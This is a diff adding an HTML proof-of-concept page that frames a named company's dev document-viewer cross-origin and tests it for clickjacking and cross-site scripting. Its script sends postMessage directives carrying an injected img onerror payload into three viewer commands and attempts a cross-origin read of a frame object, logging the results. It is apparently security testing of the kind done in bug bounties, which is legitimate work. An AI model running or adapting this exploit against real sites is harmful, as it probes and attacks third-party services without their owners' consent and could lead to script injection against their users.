@@ -1,0 +1,33 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html>
+<meta charset="utf-8">
+<title>DV framing test (intent 20602)</title>
+<h1>research.alpha-sense.com /document-viewer/dev/index.html framed cross-origin</h1>
+<p>Demonstrates that the 2019 dev document-viewer build has no X-Frame-Options and no
+frame-ancestors CSP, and sends it the viewer's own postMessage directives.</p>
+<pre id="log"></pre>
+<iframe id="f" width="900" height="400"
+  src="https://research.alpha-sense.com/document-viewer/dev/index.html?isAMR=true&docId=zqframe1&jumpSentence=zqframe2"></iframe>
+<script>
+var log = function (s) { document.getElementById('log').textContent += s + '\n'; };
+var f = document.getElementById('f');
+f.onload = function () {
+  log('iframe load event fired -> framing is allowed (no XFO, no frame-ancestors)');
+  var payloads = [
+    {type: 'jumpToSentence',  value: {statementId: '"><img src=x onerror=alert(document.domain)>', page: 1}},
+    {type: 'jumpToStatement', value: {statementId: '"><img src=x onerror=alert(document.domain)>', page: 1}},
+    {type: 'jumpToTable',     value: {statementId: '"><img src=x onerror=alert(document.domain)>', page: 1, tableId: '"><img src=x onerror=alert(document.domain)>'}}
+  ];
+  payloads.forEach(function (p, i) {
+    setTimeout(function () {
+      f.contentWindow.postMessage(p, '*');
+      log('posted ' + p.type);
+    }, 1200 + i * 400);
+  });
+  setTimeout(function () {
+    try { var x = f.contentWindow.AS; log('cross-origin read of frame AS: ' + x); }
+    catch (e) { log('cross-origin read of frame AS threw: ' + e.name); }
+  }, 3200);
+};
+window.addEventListener('message', function (e) { log('got message back from ' + e.origin + ': ' + JSON.stringify(e.data).slice(0, 200)); });
+</script>
